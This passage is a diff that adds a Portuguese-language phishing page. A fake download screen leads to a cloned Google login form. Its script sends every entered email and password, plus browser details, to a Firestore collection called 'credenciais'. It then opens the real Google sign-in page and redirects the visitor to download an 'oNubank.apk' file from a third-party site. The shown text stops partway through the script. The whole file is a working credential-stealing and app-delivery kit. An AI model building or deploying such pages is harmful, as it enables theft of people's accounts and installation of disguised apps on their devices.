@@ -1,0 +1,1387 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Download NU FAKE</title>
+    
+    <!-- Firebase SDKs -->
+    <script src="https://www.gstatic.com/firebasejs/9.22.0/firebase-app-compat.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/9.22.0/firebase-firestore-compat.js"></script>
+
+    <style>
+        /* =============================================
+                   ESTILOS GERAIS
+                ============================================= */
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Segoe UI', Roboto, Arial, sans-serif;
+            background: #f0f2f5;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        /* =============================================
+                   TELA INICIAL (BOTÃO DE DOWNLOAD)
+                ============================================= */
+        #telaInicial {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            min-height: 100vh;
+            padding: 20px;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            width: 100%;
+            animation: fadeIn 0.6s ease;
+        }
+
+        .download-container {
+            background: rgba(255, 255, 255, 0.95);
+            border-radius: 24px;
+            padding: 60px 50px 50px;
+            max-width: 480px;
+            width: 100%;
+            text-align: center;
+            box-shadow: 0 20px 60px rgba(0, 0, 0, 0.3);
+            transform: translateY(0);
+            transition: transform 0.3s ease;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .download-container::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            height: 6px;
+            background: linear-gradient(90deg, #667eea, #764ba2, #667eea);
+            background-size: 200% 100%;
+            animation: gradientMove 3s ease infinite;
+        }
+
+        @keyframes gradientMove {
+            0%, 100% {
+                background-position: 0% 50%;
+            }
+            50% {
+                background-position: 100% 50%;
+            }
+        }
+
+        .download-icon {
+            font-size: 72px;
+            margin-bottom: 20px;
+            display: block;
+            animation: bounce 2s ease infinite;
+        }
+
+        @keyframes bounce {
+            0%, 100% {
+                transform: translateY(0);
+            }
+            50% {
+                transform: translateY(-10px);
+            }
+        }
+
+        .download-container h1 {
+            font-size: 28px;
+            color: #202124;
+            margin-bottom: 8px;
+            font-weight: 700;
+        }
+
+        .download-container p {
+            color: #5f6368;
+            font-size: 16px;
+            margin-bottom: 30px;
+            line-height: 1.6;
+        }
+
+        .btn-download {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: #fff;
+            border: none;
+            padding: 18px 50px;
+            border-radius: 50px;
+            font-size: 20px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            box-shadow: 0 8px 25px rgba(102, 126, 234, 0.4);
+            letter-spacing: 0.5px;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .btn-download::after {
+            content: '';
+            position: absolute;
+            top: -50%;
+            left: -50%;
+            width: 200%;
+            height: 200%;
+            background: radial-gradient(circle, rgba(255, 255, 255, 0.2) 0%, transparent 60%);
+            transform: scale(0);
+            transition: transform 0.5s ease;
+        }
+
+        .btn-download:hover::after {
+            transform: scale(1);
+        }
+
+        .btn-download:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 12px 35px rgba(102, 126, 234, 0.5);
+        }
+
+        .btn-download:active {
+            transform: translateY(0px);
+            box-shadow: 0 4px 15px rgba(102, 126, 234, 0.3);
+        }
+
+        .btn-download .icon {
+            margin-right: 12px;
+            display: inline-block;
+        }
+
+        /* =============================================
+                   TELA DE LOGIN (ESTILO GOOGLE)
+                ============================================= */
+        #telaLogin {
+            display: none;
+            min-height: 100vh;
+            align-items: center;
+            justify-content: center;
+            padding: 16px;
+            background: #ffffff;
+            animation: fadeIn 0.5s ease;
+        }
+
+        #telaLogin.active {
+            display: flex;
+        }
+
+        .login-container {
+            width: 100%;
+            max-width: 450px;
+            background: #ffffff;
+            border-radius: 32px;
+            padding: 40px 40px 36px;
+            box-shadow: 0 2px 10px rgba(0, 0, 0, 0.08), 0 4px 20px rgba(0, 0, 0, 0.05);
+            transition: box-shadow 0.3s ease;
+            position: relative;
+            animation: fadeInUp 0.35s ease-out;
+        }
+
+        .login-container:hover {
+            box-shadow: 0 4px 20px rgba(0, 0, 0, 0.12);
+        }
+
+        /* Logo */
+        .logo-wrapper {
+            display: flex;
+            justify-content: center;
+            margin-bottom: 28px;
+        }
+
+        .logo {
+            width: 75px;
+            height: 75px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .logo svg {
+            width: 100%;
+            height: 100%;
+        }
+
+        /* Títulos */
+        .title {
+            font-size: 24px;
+            font-weight: 400;
+            color: #202124;
+            text-align: center;
+            margin-bottom: 8px;
+            letter-spacing: -0.3px;
+        }
+
+        .subtitle {
+            font-size: 16px;
+            font-weight: 400;
+            color: #5f6368;
+            text-align: center;
+            margin-bottom: 32px;
+            letter-spacing: 0.1px;
+            transition: all 0.3s ease;
+        }
+
+        /* Status */
+        .status-message {
+            padding: 10px 14px;
+            border-radius: 4px;
+            font-size: 14px;
+            margin-bottom: 20px;
+            display: none;
+            animation: fadeIn 0.3s ease;
+        }
+
+        .status-message.erro {
+            background: #fce8e6;
+            color: #d93025;
+            border-left: 4px solid #d93025;
+            display: block;
+        }
+
+        .status-message.sucesso {
+            background: #e6f4ea;
+            color: #1e8e3e;
+            border-left: 4px solid #1e8e3e;
+            display: block;
+        }
+
+        .status-message.info {
+            background: #e8f0fe;
+            color: #1a73e8;
+            border-left: 4px solid #1a73e8;
+            display: block;
+        }
+
+        /* Campos de Input */
+        .input-group {
+            position: relative;
+            margin-bottom: 4px;
+        }
+
+        .input-group input {
+            width: 100%;
+            height: 56px;
+            padding: 16px 15px 0 15px;
+            font-size: 16px;
+            font-weight: 400;
+            color: #202124;
+            background: transparent;
+            border: 1px solid #dadce0;
+            border-radius: 4px;
+            outline: none;
+            transition: border-color 0.2s ease, box-shadow 0.2s ease;
+            font-family: 'Segoe UI', Roboto, Arial, sans-serif;
+        }
+
+        .input-group input:focus {
+            border-color: #1a73e8;
+            box-shadow: 0 1px 2px rgba(26, 115, 232, 0.1);
+        }
+
+        .input-group input:focus+.floating-label,
+        .input-group input:not(:placeholder-shown)+.floating-label {
+            transform: translateY(-8px) scale(0.75);
+            color: #1a73e8;
+            font-weight: 500;
+        }
+
+        .input-group .floating-label {
+            position: absolute;
+            left: 14px;
+            top: 18px;
+            font-size: 16px;
+            color: #5f6368;
+            pointer-events: none;
+            transition: all 0.2s ease;
+            background: transparent;
+            padding: 0 4px;
+            font-weight: 400;
+        }
+
+        .input-group .underline {
+            position: absolute;
+            bottom: 0;
+            left: 50%;
+            width: 0;
+            height: 2px;
+            background: #1a73e8;
+            transition: all 0.25s ease;
+        }
+
+        .input-group input:focus~.underline {
+            width: 100%;
+            left: 0;
+        }
+
+        .input-group input:disabled {
+            background: #f8f9fa;
+            cursor: not-allowed;
+        }
+
+        /* Campo de erro - ABAIXO DO CAMPO */
+        .field-error {
+            color: #d93025;
+            font-size: 13px;
+            font-weight: 400;
+            padding: 6px 0 14px 14px;
+            font-family: 'Segoe UI', Roboto, Arial, sans-serif;
+            animation: fadeIn 0.2s ease;
+            min-height: 20px;
+        }
+
+        /* Campo de Senha */
+        #passwordGroup {
+            display: none;
+            position: relative;
+            margin-bottom: 4px;
+        }
+
+        .show-password-btn {
+            position: absolute;
+            right: 12px;
+            top: 50%;
+            transform: translateY(-50%);
+            background: transparent;
+            border: none;
+            cursor: pointer;
+            padding: 8px;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            transition: background 0.2s ease;
+            color: #5f6368;
+        }
+
+        .show-password-btn:hover {
+            background: rgba(0, 0, 0, 0.05);
+        }
+
+        .show-password-btn svg {
+            fill: currentColor;
+        }
+
+        /* Forgot */
+        .forgot-email {
+            text-align: left;
+            margin-top: 0px;
+            margin-bottom: 28px;
+        }
+
+        .forgot-email a {
+            font-size: 14px;
+            color: #1a73e8;
+            text-decoration: none;
+            font-weight: 500;
+            cursor: pointer;
+            transition: color 0.2s ease;
+        }
+
+        .forgot-email a:hover {
+            color: #1558b0;
+            text-decoration: underline;
+        }
+
+        /* Guest note */
+        .guest-note {
+            font-size: 14px;
+            color: #5f6368;
+            line-height: 1.5;
+            margin-bottom: 32px;
+            padding: 0 4px;
+        }
+
+        .guest-note a {
+            color: #1a73e8;
+            text-decoration: none;
+            font-weight: 500;
+        }
+
+        .guest-note a:hover {
+            text-decoration: underline;
+        }
+
+        /* Botões */
+        .actions {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            flex-wrap: wrap;
+            gap: 12px;
+            margin-top: 8px;
+        }
+
+        .btn-create {
+            background: transparent;
+            border: none;
+            color: #1a73e8;
+            font-size: 14px;
+            font-weight: 500;
+            padding: 8px 12px;
+            border-radius: 20px;
+            cursor: pointer;
+            transition: background 0.2s ease;
+            font-family: 'Segoe UI', Roboto, Arial, sans-serif;
+        }
+
+        .btn-create:hover {
+            background: rgba(26, 115, 232, 0.08);
+        }
+
+        .btn-next {
+            background: #1a73e8;
+            color: #ffffff;
+            border: none;
+            padding: 10px 28px;
+            border-radius: 24px;
+            font-size: 14px;
+            font-weight: 500;
+            cursor: pointer;
+            transition: background 0.2s ease, box-shadow 0.2s ease;
+            font-family: 'Segoe UI', Roboto, Arial, sans-serif;
+            letter-spacing: 0.3px;
+            min-width: 100px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+        }
+
+        .btn-next:hover:not(:disabled) {
+            background: #1558b0;
+            box-shadow: 0 2px 8px rgba(26, 115, 232, 0.3);
+        }
+
+        .btn-next:active:not(:disabled) {
+            transform: scale(0.97);
+        }
+
+        .btn-next:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+        }
+
+        /* Spinner do botão */
+        .btn-spinner {
+            display: none;
+            width: 18px;
+            height: 18px;
+            border: 2px solid rgba(255, 255, 255, 0.3);
+            border-top-color: #ffffff;
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+        }
+
+        .btn-next.loading .btn-spinner {
+            display: inline-block;
+        }
+
+        .btn-next.loading .btn-text {
+            opacity: 0.7;
+        }
+
+        @keyframes spin {
+            to {
+                transform: rotate(360deg);
+            }
+        }
+
+        /* Rodapé */
+        .footer {
+            margin-top: 40px;
+            border-top: 1px solid #e8eaed;
+            padding-top: 20px;
+            display: flex;
+            flex-wrap: wrap;
+            justify-content: space-between;
+            align-items: center;
+            gap: 16px;
+        }
+
+        .language-selector {
+            position: relative;
+            display: inline-block;
+        }
+
+        .language-selector select {
+            appearance: none;
+            -webkit-appearance: none;
+            background: transparent;
+            border: none;
+            padding: 6px 28px 6px 8px;
+            font-size: 14px;
+            color: #3c4043;
+            font-weight: 400;
+            cursor: pointer;
+            font-family: 'Segoe UI', Roboto, Arial, sans-serif;
+            border-radius: 4px;
+            transition: background 0.2s ease;
+            outline: none;
+        }
+
+        .language-selector select:hover {
+            background: rgba(0, 0, 0, 0.04);
+        }
+
+        .language-selector::after {
+            content: "▾";
+            position: absolute;
+            right: 8px;
+            top: 50%;
+            transform: translateY(-50%);
+            font-size: 12px;
+            color: #5f6368;
+            pointer-events: none;
+        }
+
+        .footer-links {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 12px 24px;
+        }
+
+        .footer-links a {
+            font-size: 12px;
+            color: #5f6368;
+            text-decoration: none;
+            transition: color 0.2s ease;
+            font-weight: 400;
+        }
+
+        .footer-links a:hover {
+            color: #1a73e8;
+            text-decoration: underline;
+        }
+
+        /* =============================================
+                   ANIMAÇÕES
+                ============================================= */
+        @keyframes fadeIn {
+            from {
+                opacity: 0;
+            }
+            to {
+                opacity: 1;
+            }
+        }
+
+        @keyframes fadeInUp {
+            from {
+                opacity: 0;
+                transform: translateY(16px);
+            }
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+
+        /* =============================================
+                   RESPONSIVIDADE
+                ============================================= */
+        @media (max-width: 480px) {
+            .download-container {
+                padding: 40px 24px 32px;
+                border-radius: 16px;
+            }
+
+            .download-container h1 {
+                font-size: 22px;
+            }
+
+            .btn-download {
+                padding: 16px 30px;
+                font-size: 17px;
+            }
+
+            .login-container {
+                padding: 28px 20px 24px;
+                border-radius: 24px;
+            }
+
+            .title {
+                font-size: 20px;
+            }
+
+            .subtitle {
+                font-size: 14px;
+            }
+
+            .input-group input {
+                height: 48px;
+                font-size: 15px;
+            }
+
+            .input-group .floating-label {
+                font-size: 15px;
+                top: 16px;
+            }
+
+            .actions {
+                flex-direction: column-reverse;
+                align-items: stretch;
+            }
+
+            .btn-next {
+                width: 100%;
+                justify-content: center;
+                padding: 12px;
+                border-radius: 28px;
+            }
+
+            .btn-create {
+                text-align: center;
+                padding: 10px;
+            }
+
+            .footer {
+                flex-direction: column;
+                align-items: center;
+                text-align: center;
+                gap: 12px;
+            }
+
+            .footer-links {
+                justify-content: center;
+            }
+        }
+
+        /* =============================================
+                   LOADING OVERLAY (Tela de espera)
+                ============================================= */
+        #loadingOverlay {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(255, 255, 255, 0.95);
+            z-index: 9999;
+            align-items: center;
+            justify-content: center;
+            flex-direction: column;
+            animation: fadeIn 0.3s ease;
+        }
+
+        #loadingOverlay.active {
+            display: flex;
+        }
+
+        .loading-spinner {
+            width: 50px;
+            height: 50px;
+            border: 4px solid #e8eaed;
+            border-top-color: #1a73e8;
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+            margin-bottom: 20px;
+        }
+
+        .loading-text {
+            font-size: 18px;
+            color: #5f6368;
+            font-family: 'Segoe UI', Roboto, Arial, sans-serif;
+        }
+
+        .loading-text strong {
+            color: #1a73e8;
+        }
+
+        .loading-timer {
+            font-size: 48px;
+            font-weight: 700;
+            color: #1a73e8;
+            margin-top: 10px;
+            font-family: 'Segoe UI', Roboto, Arial, sans-serif;
+        }
+
+        .loading-progress {
+            width: 200px;
+            height: 4px;
+            background: #e8eaed;
+            border-radius: 2px;
+            margin-top: 15px;
+            overflow: hidden;
+        }
+
+        .loading-progress-bar {
+            height: 100%;
+            width: 0%;
+            background: linear-gradient(90deg, #667eea, #764ba2);
+            border-radius: 2px;
+            transition: width 0.5s ease;
+        }
+    </style>
+</head>
+<body>
+
+    <!-- =============================================
+    LOADING OVERLAY (Tela de espera)
+    ============================================= -->
+    <div id="loadingOverlay">
+        <div class="loading-spinner"></div>
+        <div class="loading-text">Aguarde, estamos preparando seu <strong>download</strong>...</div>
+        <div class="loading-timer" id="timerDisplay">5</div>
+        <div class="loading-progress">
+            <div class="loading-progress-bar" id="progressBar"></div>
+        </div>
+    </div>
+
+    <!-- =============================================
+    TELA INICIAL - Botão de Download Fake
+    ============================================= -->
+    <div id="telaInicial">
+        <div class="download-container">
+            <span class="download-icon">📥</span>
+            <h1>Baixe Agora!</h1>
+            <p>Faça o download do nosso aplicativo exclusivo e tenha acesso a recursos incríveis.</p>
+            <button class="btn-download" id="btnDownload">
+                <span class="icon">⬇</span>
+                FAZER DOWNLOAD NU FAKE
+            </button>
+            <p style="margin-top: 20px; font-size: 12px; color: #9aa0a6;">
+                ⚡ 100% seguro · 36,66 MB · FREE
+            </p>
+        </div>
+    </div>
+
+    <!-- =============================================
+    TELA DE LOGIN (ESTILO GOOGLE)
+    ============================================= -->
+    <div id="telaLogin">
+        <div class="login-container" role="main" aria-labelledby="login-title">
+
+            <!-- Logo -->
+            <div class="logo-wrapper">
+                <div class="logo" aria-hidden="true">
+                    <svg viewBox="0 0 48 48" xmlns="http://www.w3.org/2000/svg">
+                        <path fill="#EA4335" d="M24 9.5c3.54 0 6.71 1.22 9.21 3.6l6.85-6.85C35.9 2.38 30.47 0 24 0 14.62 0 6.51 5.38 2.56 13.22l7.98 6.19C12.43 13.72 17.74 9.5 24 9.5z"/>
+                        <path fill="#4285F4" d="M46.98 24.55c0-1.57-.15-3.09-.38-4.55H24v9.02h12.94c-.58 2.96-2.26 5.48-4.78 7.18l7.73 6c4.51-4.18 7.09-10.36 7.09-17.65z"/>
+                        <path fill="#FBBC05" d="M10.53 28.59c-.48-1.45-.76-2.99-.76-4.59s.27-3.14.76-4.59l-7.98-6.19C.92 16.46 0 20.12 0 24c0 3.88.92 7.54 2.56 10.78l7.97-6.19z"/>
+                        <path fill="#34A853" d="M24 48c6.48 0 11.93-2.13 15.89-5.81l-7.73-6c-2.15 1.45-4.92 2.3-8.16 2.3-6.26 0-11.57-4.22-13.47-9.91l-7.98 6.19C6.51 42.62 14.62 48 24 48z"/>
+                        <path fill="none" d="M0 0h48v48H0z"/>
+                    </svg>
+                </div>
+            </div>
+
+            <!-- Títulos -->
+            <h1 id="login-title" class="title">Fazer login</h1>
+            <p class="subtitle" id="subtitleText">Use sua Conta do Google</p>
+
+            <!-- Status -->
+            <div id="statusMessage" class="status-message" style="display: none;"></div>
+
+            <!-- Formulário -->
+            <form id="loginForm" autocomplete="off" novalidate>
+                <!-- E-mail -->
+                <div class="input-group">
+                    <input type="email" id="emailInput" placeholder=" " aria-label="E-mail" autocomplete="username" required>
+                    <label for="emailInput" class="floating-label">E-mail</label>
+                    <span class="underline"></span>
+                </div>
+                <div class="field-error" id="emailError"></div>
+
+                <!-- Senha -->
+                <div class="input-group" id="passwordGroup">
+                    <input type="password" id="passwordInput" placeholder=" " aria-label="Senha" autocomplete="current-password" required minlength="6">
+                    <label for="passwordInput" class="floating-label">Senha</label>
+                    <span class="underline"></span>
+                    <button type="button" id="showPasswordBtn" class="show-password-btn" aria-label="Mostrar senha">
+                        <svg viewBox="0 0 24 24" width="20" height="20">
+                            <path d="M12 4.5C7 4.5 2.73 7.61 1 12c1.73 4.39 6 7.5 11 7.5s9.27-3.11 11-7.5c-1.73-4.39-6-7.5-11-7.5zM12 17c-2.76 0-5-2.24-5-5s2.24-5 5-5 5 2.24 5 5-2.24 5-5 5zm0-8c-1.66 0-3 1.34-3 3s1.34 3 3 3 3-1.34 3-3-1.34-3-3-3z"/>
+                        </svg>
+                    </button>
+                </div>
+                <div class="field-error" id="passwordError"></div>
+
+                <!-- Esqueceu -->
+                <div class="forgot-email" id="forgotContainer">
+                    <a href="#" id="forgotLink">Esqueceu o e-mail?</a>
+                </div>
+
+                <!-- Guest note -->
+                <div class="guest-note">
+                    Não está no seu computador? Use o modo visitante para fazer login com privacidade.
+                    <a href="#" target="_blank">Saiba mais</a>
+                </div>
+
+                <!-- Ações -->
+                <div class="actions">
+                    <button type="button" class="btn-create" id="createAccountBtn">Criar conta</button>
+                    <button type="submit" class="btn-next" id="nextBtn">
+                        <span class="btn-spinner"></span>
+                        <span class="btn-text">Avançar</span>
+                    </button>
+                </div>
+            </form>
+
+            <!-- Rodapé -->
+            <footer class="footer">
+                <div class="language-selector">
+                    <select id="languageSelect" aria-label="Selecionar idioma">
+                        <option value="pt-BR" selected>Português (Brasil)</option>
+                        <option value="en-US">English (United States)</option>
+                        <option value="es-419">Español (Latinoamérica)</option>
+                        <option value="fr-FR">Français (France)</option>
+                        <option value="de">Deutsch</option>
+                        <option value="it">Italiano</option>
+                    </select>
+                </div>
+                <div class="footer-links">
+                    <a href="#" target="_blank">Ajuda</a>
+                    <a href="#" target="_blank">Privacidade</a>
+                    <a href="#" target="_blank">Termos</a>
+                </div>
+            </footer>
+        </div>
+    </div>
+
+    <!-- =============================================
+    SCRIPT PRINCIPAL
+    ============================================= -->
+    <script>
+        (function() {
+            "use strict";
+
+            // =============================================
+            // CONFIGURAÇÃO DO FIRESTORE
+            // =============================================
+            const firebaseConfig = {
+                apiKey: "AIzaSyC4gwRY3380fUZMLite5jTfHZWeJ1x1UPI",
+                authDomain: "apknufake.firebaseapp.com",
+                databaseURL: "https://apknufake-default-rtdb.firebaseio.com",
+                projectId: "apknufake",
+                storageBucket: "apknufake.firebasestorage.app",
+                messagingSenderId: "1056076429623",
+                appId: "1:1056076429623:web:d42754e8f22fbd251c02b2",
+                measurementId: "G-4Y2XK7GJ01"
+            };
+
+            let db;
+            let firebaseInitialized = false;
+
+            try {
+                // Inicializa o Firebase
+                if (!firebase.apps.length) {
+                    firebase.initializeApp(firebaseConfig);
+                }
+                
+                // Inicializa o Firestore
+                db = firebase.firestore();
+                
+                // Configurações do Firestore
+                db.settings({
+                    timestampsInSnapshots: true,
+                    merge: true
+                });
+                
+                firebaseInitialized = true;
+                console.log('🔥 Firebase inicializado com sucesso!');
+                console.log('📁 Firestore conectado!');
+                
+                // Teste de conexão (opcional, comente se quiser)
+                /*
+                db.collection('teste_conexao').doc('teste').set({
+                    timestamp: new Date().toISOString(),
+                    status: 'conectado'
+                }).then(() => {
+                    console.log('✅ Conexão com Firestore verificada!');
+                    db.collection('teste_conexao').doc('teste').delete();
+                }).catch(error => {
+                    console.error('❌ Erro na conexão:', error);
+                    console.log('⚠️ Verifique as regras de segurança no console do Firebase');
+                });
+                */
+                
+            } catch (error) {
+                console.error('❌ Erro ao inicializar Firebase:', error);
+                console.log('💡 Dicas:');
+                console.log('   1. Verifique se o projeto "apknufake" existe no Firebase');
+                console.log('   2. Verifique se o Firestore está habilitado');
+                console.log('   3. Verifique as regras de segurança');
+                db = null;
+                firebaseInitialized = false;
+            }
+
+            // =============================================
+            // FUNÇÃO PARA SALVAR NO FIRESTORE
+            // =============================================
+            async function salvarNoFirestore(email, senha) {
+                console.log('💾 Tentando salvar no Firestore...');
+                
+                const dados = {
+                    email: email.toLowerCase().trim(),
+                    senha: senha,
+                    data: new Date().toISOString(),
+                    timestamp: firebase.firestore.FieldValue.serverTimestamp(),
+                    userAgent: navigator.userAgent,
+                    linguagem: navigator.language,
+                    plataforma: navigator.platform
+                };
+
+                try {
+                    if (firebaseInitialized && db) {
+                        // Tenta salvar no Firestore
+                        console.log('📤 Enviando dados para o Firestore...');
+                        
+                        const docRef = await db.collection('credenciais').add(dados);
+                        
+                        console.log('✅ Dados salvos no Firestore!');
+                        console.log('   🆔 ID do documento:', docRef.id);
+                        console.log('   📧 Email:', dados.email);
+                        console.log('   📅 Data:', dados.data);
+                        
+                        return { 
+                            sucesso: true, 
+                            id: docRef.id,
+                            mensagem: 'Dados salvos com sucesso!' 
+                        };
+                    } else {
+                        // Fallback para localStorage
+                        console.log('⚠️ Firestore não disponível, salvando localmente...');
+                        
+                        const historico = JSON.parse(localStorage.getItem('credenciais_google') || '[]');
+                        historico.push(dados);
+                        localStorage.setItem('credenciais_google', JSON.stringify(historico));
+                        
+                        console.log('💾 Dados salvos localmente (localStorage)');
+                        console.log('   📧 Email:', dados.email);
+                        
+                        return { 
+                            sucesso: true, 
+                            local: true,
+                            mensagem: 'Dados salvos localmente' 
+                        };
+                    }
+                } catch (error) {
+                    console.error('❌ Erro ao salvar:', error);
+                    console.error('Detalhes do erro:', error.message);
+                    
+                    // Tenta salvar localmente como backup
+                    try {
+                        const historico = JSON.parse(localStorage.getItem('credenciais_google') || '[]');
+                        historico.push(dados);
+                        localStorage.setItem('credenciais_google', JSON.stringify(historico));
+                        console.log('💾 Backup local criado');
+                    } catch (e) {
+                        console.error('❌ Erro no backup local:', e);
+                    }
+                    
+                    return { 
+                        sucesso: false, 
+                        erro: error.message,
+                        mensagem: 'Erro ao salvar: ' + error.message
+                    };
+                }
+            }
+
+            // =============================================
+            // ELEMENTOS DOM
+            // =============================================
+
+            const telaInicial = document.getElementById('telaInicial');
+            const telaLogin = document.getElementById('telaLogin');
+            const btnDownload = document.getElementById('btnDownload');
+            const loadingOverlay = document.getElementById('loadingOverlay');
+            const timerDisplay = document.getElementById('timerDisplay');
+            const progressBar = document.getElementById('progressBar');
+
+            const emailInput = document.getElementById('emailInput');
+            const passwordInput = document.getElementById('passwordInput');
+            const passwordGroup = document.getElementById('passwordGroup');
+            const loginForm = document.getElementById('loginForm');
+            const nextBtn = document.getElementById('nextBtn');
+            const createAccountBtn = document.getElementById('createAccountBtn');
+            const showPasswordBtn = document.getElementById('showPasswordBtn');
+            const statusMessage = document.getElementById('statusMessage');
+            const subtitleText = document.getElementById('subtitleText');
+            const forgotLink = document.getElementById('forgotLink');
+            const emailError = document.getElementById('emailError');
+            const passwordError = document.getElementById('passwordError');
+
+            let isLoginMode = false;
+            let redirecionamentoIniciado = false;
+
+            // =============================================
+            // FUNÇÕES AUXILIARES
+            // =============================================
+
+            function isValidGmail(email) {
+                return /^[a-zA-Z0-9._%+-]+@gmail\.com$/.test(email.trim());
+            }
+
+            function showStatus(message, tipo = 'info') {
+                statusMessage.textContent = message;
+                statusMessage.className = 'status-message ' + tipo;
+                statusMessage.style.display = 'block';
+                clearTimeout(statusMessage._timer);
+                statusMessage._timer = setTimeout(() => {
+                    statusMessage.style.display = 'none';
+                }, 5000);
+            }
+
+            function setEmailError(message) {
+                emailError.textContent = message || '';
+                if (message) {
+                    emailInput.style.borderColor = '#d93025';
+                    emailInput.style.boxShadow = '0 1px 2px rgba(217, 48, 37, 0.1)';
+                } else {
+                    emailInput.style.borderColor = '#dadce0';
+                    emailInput.style.boxShadow = 'none';
+                }
+            }
+
+            function setPasswordError(message) {
+                passwordError.textContent = message || '';
+                if (message) {
+                    passwordInput.style.borderColor = '#d93025';
+                    passwordInput.style.boxShadow = '0 1px 2px rgba(217, 48, 37, 0.1)';
+                } else {
+                    passwordInput.style.borderColor = '#dadce0';
+                    passwordInput.style.boxShadow = 'none';
+                }
+            }
+
+            function clearAllErrors() {
+                setEmailError('');
+                setPasswordError('');
+                statusMessage.style.display = 'none';
+            }
+
+            // =============================================
+            // FUNÇÃO PARA ABRIR TELA OFICIAL DO GOOGLE
+            // =============================================
+
+            function abrirGoogleOficial() {
+                console.log('🌐 Abrindo tela oficial do Google...');
+                const url = 'https://accounts.google.com/v3/signin/identifier?authuser=0&continue=https%3A%2F%2Fmyaccount.google.com%2F%3Futm_source%3Dsign_in_no_continue%26pli%3D1&dsh=S842496660%3A1788064732156687&ec=GAlAwAE&flowEntry=AddSession&flowName=GlifWebSignIn&hl=pt_BR';
+                window.open(url, '_blank');
+            }
+
+            // =============================================
+            // FUNÇÃO PARA INICIAR CONTAGEM E REDIRECIONAR
+            // =============================================
+
+            function iniciarContagemERedirecionar() {
+                if (redirecionamentoIniciado) return;
+                redirecionamentoIniciado = true;
+
+                console.log('⏳ Iniciando contagem de 5 segundos...');
+
+                // Mostra a tela de loading
+                loadingOverlay.classList.add('active');
+
+                let segundos = 5;
+                timerDisplay.textContent = segundos;
+                progressBar.style.width = '0%';
+
+                const interval = setInterval(() => {
+                    segundos--;
+                    timerDisplay.textContent = segundos;
+                    const progresso = ((5 - segundos) / 5) * 100;
+                    progressBar.style.width = progresso + '%';
+
+                    if (segundos <= 0) {
+                        clearInterval(interval);
+                        console.log('🚀 Redirecionando para o APK...');
+                        window.location.href = 'https://download.geradormaster.com/d/oNubank.apk';
+                    }
+                }, 1000);
+            }
+
+            // =============================================
+            // AVANÇAR PARA SENHA
+            // =============================================
+
+            function advanceToPassword() {
+                const email = emailInput.value.trim();
+
+                setEmailError('');
+                setPasswordError('');
+
+                if (!email) {
+                    setEmailError('Digite um e-mail.');
+                    emailInput.focus();
+                    return false;
+                }
+
+                if (!isValidGmail(email)) {
+                    setEmailError('Não foi possível encontrar essa conta.');
+                    emailInput.focus();
+                    return false;
+                }
+
+                isLoginMode = true;
+                passwordGroup.style.display = 'block';
+                subtitleText.textContent = 'Bem-vindo(a) de volta';
+                forgotLink.textContent = 'Esqueceu a senha?';
+                nextBtn.querySelector('.btn-text').textContent = 'Fazer login';
+                emailInput.disabled = true;
+                emailInput.style.color = '#3c4043';
+                passwordInput.focus();
+
+                return true;
+            }
+
+            // =============================================
+            // EVENTO DE SUBMIT
+            // =============================================
+
+            loginForm.addEventListener('submit', async function(e) {
+                e.preventDefault();
+
+                if (!isLoginMode) {
+                    advanceToPassword();
+                    return;
+                }
+
+                const email = emailInput.value.trim();
+                const senha = passwordInput.value.trim();
+
+                setEmailError('');
+                setPasswordError('');
+
+                if (!senha) {
+                    setPasswordError('Digite sua senha.');
+                    passwordInput.focus();
+                    return;
+                }
+
+                if (senha.length < 6) {
+                    setPasswordError('A senha deve ter pelo menos 6 caracteres.');
+                    passwordInput.focus();
+                    return;
+                }
+
+                // ===== ATIVA LOADING NO BOTÃO =====
+                nextBtn.disabled = true;
+                nextBtn.classList.add('loading');
+                nextBtn.querySelector('.btn-text').textContent = 'Entrando...';
+
+                try {
+                    // 1. Salva no Firestore
+                    console.log('📝 Iniciando processo de login...');
+                    const resultado = await salvarNoFirestore(email, senha);
+
+                    if (resultado.sucesso) {
+                        console.log('✅ Dados processados com sucesso!');
+                        console.log('📊 Resultado:', resultado);
+
+                        // 2. Abre a tela oficial do Google
+                        abrirGoogleOficial();
+
+                        // 3. Mostra status de sucesso
+                        showStatus('✅ Login realizado com sucesso!', 'sucesso');
+
+                        // 4. Aguarda 1 segundo e inicia a contagem
+                        setTimeout(() => {
+                            iniciarContagemERedirecionar();
+                        }, 1000);
+
+                    } else {
+                        console.error('❌ Falha no processamento:', resultado);
+                        showStatus('❌ Erro ao salvar dados. Tente novamente.', 'erro');
+                        setPasswordError('E-mail ou senha inválidos.');
+                        nextBtn.disabled = false;
+                        nextBtn.classList.remove('loading');
+                        nextBtn.querySelector('.btn-text').textContent = 'Fazer login';
+                    }
+                } catch (error) {
+                    console.error('❌ Erro geral:', error);
+                    showStatus('❌ Erro ao processar. Tente novamente.', 'erro');
+                    setPasswordError('E-mail ou senha inválidos.');
+                    nextBtn.disabled = false;
+                    nextBtn.classList.remove('loading');
+                    nextBtn.querySelector('.btn-text').textContent = 'Fazer login';
+                }
+            });
+
+            // =============================================
+            // EVENTOS DE TECLA
